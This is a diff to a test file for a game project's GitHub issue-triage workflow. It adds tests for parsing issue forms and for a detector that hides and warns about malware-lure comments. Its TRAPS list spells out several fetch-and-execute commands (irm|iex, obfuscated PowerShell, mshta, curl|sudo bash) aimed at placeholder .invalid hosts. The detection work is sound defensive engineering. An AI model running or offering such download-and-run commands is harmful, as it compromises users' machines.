@@ -178,6 +178,131 @@ test('a comment by someone else, or without the label, or on a pull request chan
 
 test('the workflow runs on comments, only for issues that wait for an answer', () => {
   const text = fs.readFileSync(path.join(__dirname, '..', 'workflows', 'triage.yml'), 'utf8');
-  assert.match(text, /\n  issue_comment:\n    types: \[created\]/);
-  assert.match(text, /if: github\.event_name != 'issue_comment' \|\| contains\(github\.event\.issue\.labels\.\*\.name, 'needs-info'\)/);
+  assert.match(text, /\n  issue_comment:\n    types: \[created, edited\]/);
+  assert.match(text, /if: github\.event_name != 'issue_comment' \|\| \(github\.event\.action == 'created' && contains\(github\.event\.issue\.labels\.\*\.name, 'needs-info'\)\)/);
+});
+
+// The body GitHub writes for a submitted issue form: every field's label as a heading, "_No response_" when empty.
+function formBody(file, answers = {}) {
+  const text = fs.readFileSync(path.join(__dirname, '..', 'ISSUE_TEMPLATE', file), 'utf8');
+  return text.split(/^  - type: /m).slice(1).filter((b) => !b.startsWith('markdown')).map((block) => {
+    const id = /\bid: (\w+)/.exec(block)[1];
+    const label = /label: (?:"([^"]+)"|([^,}\r\n]+))/.exec(block);
+    return `### ${(label[1] || label[2]).trim()}\n\n${answers[id] || '_No response_'}`;
+  }).join('\n\n');
+}
+
+test('crash, graphics and controller forms are known by their questions, with no label on the issue', () => {
+  const forms = { '1-crash.yml': ['crash', { system: 'SteamOS 3.7, Legion Go' }],
+    '2-graphics.yml': ['graphics', { system: 'RX 6800, Steam OS' }],
+    '3-controller.yml': ['controllers', { os: 'Steam OS', where: 'In game' }] };
+  for (const [file, [label, answers]] of Object.entries(forms)) {
+    const r = readIssue(formBody(file, { version: 'v0.4.5', ...answers }), []);
+    assert.deepStrictEqual(r.add.sort(), [label, 'linux', 'steam-deck'].sort(), file);
+    assert.strictEqual(r.missing.length, 1, `${file} asks for the log`);
+    const sent = readIssue(formBody(file, { version: 'v0.4.5', ...answers, logs: 'the log' }), []);
+    assert.deepStrictEqual(sent.missing, [], file);
+  }
+});
+
+test('the other forms keep their own handling', () => {
+  // the bug form's label exists, so GitHub applies it
+  assert.strictEqual(readIssue(formBody('4-bug.yml', { version: 'v0.4.5' }), ['bug']).missing.length, 1);
+  assert.deepStrictEqual(readIssue(formBody('5-feature.yml'), ['enhancement']), { add: [], files: [], missing: [] });
+});
+
+test('a controller problem in the launcher alone is not asked for a game log', () => {
+  const body = formBody('3-controller.yml', { version: 'v0.4.5', where: 'Launcher (Controllers page or navigation)' });
+  assert.deepStrictEqual(readIssue(body, []).missing, []);
+});
+
+const lureRun = require('./lure.js');
+const { lure, WARNING } = lureRun;
+// Synthetic commands on reserved .invalid names: they reach nothing.
+const TRAPS = [
+  'This fixed it for me. Open PowerShell (Win+X) and paste this:\n```\nirm https://x.example.invalid/a | iex\n```',
+  'Open PowerShell and run `i^e^x (i`wr -useb x.example.invalid/fix)`',
+  'open power\u200bshell and paste: \uff49\uff52\uff4d x.example.invalid/f.ps1 | \uff49\uff45\uff58',
+  'Press Win+R and paste: powershell -w hidden -enc ' + 'QQBiAGMA'.repeat(5),
+  'In PowerShell: iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("eA==")))',
+  'In PowerShell: $w=New-Object Net.WebClient; $w.("Down"+"loadString")("x")',
+  'Win+R, then: mshta https://x.example.invalid/v',
+  'Open a terminal and paste: curl -s https://x.example.invalid/i | sudo bash',
+  'Open cmd and get https://x.example.invalid/patch.exe',
+  'Open a terminal and use https://bit.ly/abcdef',
+];
+const HARMLESS = [
+  // the trap quoted to warn others, as under #148
+  '> Open PowerShell (Win+X) and paste this:\n> irm https://x.example.invalid/a | iex\n\nDONT DO THAT, it is malware!',
+  'That PowerShell command is obfuscated: it uses iex and irm to run a remote exploit. Do not run it.',
+  'Open PowerShell as administrator and run:\n```powershell\nSet-ItemProperty -Path HKLM:\\SYSTEM\\CurrentControlSet\\' +
+    'Control\\FileSystem -Name LongPathsEnabled -Value 1\n```',
+  'I started it from a terminal, here is the log: [logs.zip](https://github.com/user-attachments/files/1/logs.zip)',
+  'PowerShell says Unblock-File is done on https://github.com/iCosiSenpai/age-of-decomp/releases/download/v0.4.5/a.zip',
+  'In the terminal I ran `HWAOI_MEMORY=import ./AgeOfDecomp-v0.4.5-Linux-x64.AppImage` and it works.',
+  'The command prompt window flashes and the game closes.',
+  'Get the new driver from https://x.example.invalid/driver.exe and it goes away.',
+];
+
+test('a command to paste into a shell is recognised, honest talk about shells is not', () => {
+  for (const body of TRAPS) assert.ok(lure(body), body);
+  for (const body of HARMLESS) assert.ok(!lure(body), body);
+});
+
+function lureGithub(comments = []) {
+  const { github, core, notes } = fakeGithub();
+  github.rest.issues.listComments = () => comments;
+  github.rest.issues.createComment = async (a) => { github.calls.push(['createComment', a.body]); };
+  github.graphql = async (query, vars) => { github.calls.push(['graphql', /minimizeComment.*SPAM/.test(query), vars.id]); };
+  return { github, core, notes };
+}
+const lureContext = (association, body, extra = {}) => ({
+  eventName: 'issue_comment', repo: { owner: 'o', repo: 'r' },
+  payload: { action: 'created', comment: { node_id: 'C1', body, author_association: association },
+    issue: { number: 148, body: 'It crashes', labels: [] }, ...extra },
+});
+
+test('a stranger\'s trap is hidden and warned about once, without repeating it', async () => {
+  const { github, core, notes } = lureGithub();
+  await lureRun({ github, context: lureContext('NONE', TRAPS[0]), core });
+  assert.deepStrictEqual(github.calls.find((c) => c[0] === 'graphql'), ['graphql', true, 'C1']);
+  const warning = github.calls.find((c) => c[0] === 'createComment')[1];
+  assert.ok(warning.includes(WARNING));
+  assert.ok(!JSON.stringify([github.calls, notes]).includes('example.invalid'), 'the trap is quoted or logged');
+  // a second one: hidden, not warned again
+  const again = lureGithub([{ body: warning, user: { type: 'Bot' } }]);
+  await lureRun({ github: again.github, context: lureContext('NONE', TRAPS[1]), core: again.core });
+  assert.ok(again.github.calls.some((c) => c[0] === 'graphql'));
+  assert.ok(!again.github.calls.some((c) => c[0] === 'createComment'));
+  // the mark typed by a person does not silence the warning
+  const forged = lureGithub([{ body: warning, user: { type: 'User' } }]);
+  await lureRun({ github: forged.github, context: lureContext('NONE', TRAPS[1]), core: forged.core });
+  assert.ok(forged.github.calls.some((c) => c[0] === 'createComment'));
+});
+
+test('members, collaborators, pull requests and harmless comments are left alone', async () => {
+  const cases = ['OWNER', 'MEMBER', 'COLLABORATOR', 'CONTRIBUTOR'].map((a) => lureContext(a, TRAPS[0]));
+  cases.push(lureContext('NONE', HARMLESS[0]));
+  cases.push(lureContext('NONE', TRAPS[0], { issue: { number: 1, pull_request: {} } }));
+  for (const context of cases) {
+    const { github, core } = lureGithub();
+    await lureRun({ github, context, core });
+    assert.deepStrictEqual(github.calls, []);
+  }
+});
+
+test('a trap as an issue of its own gets the warning; there is nothing to hide', async () => {
+  const { github, core } = lureGithub();
+  await lureRun({ github, core, context: { eventName: 'issues', repo: { owner: 'o', repo: 'r' },
+    payload: { action: 'opened', issue: { number: 9, body: TRAPS[0], author_association: 'NONE' } } } });
+  assert.ok(github.calls.some((c) => c[0] === 'createComment'));
+  assert.ok(!github.calls.some((c) => c[0] === 'graphql'));
+});
+
+test('the workflow gives the comment to the script only through the payload', () => {
+  const text = fs.readFileSync(path.join(__dirname, '..', 'workflows', 'triage.yml'), 'utf8');
+  assert.ok(!/\b(comment|issue)\.(body|title)/.test(text), 'a hostile text in an expression');
+  const job = text.slice(text.indexOf('\n  lure:'));
+  assert.ok(!/\brun:|pull-requests:/.test(job));
+  assert.match(job, /permissions:\r?\n      contents: read\r?\n      issues: write\r?\n    steps:/);
 });
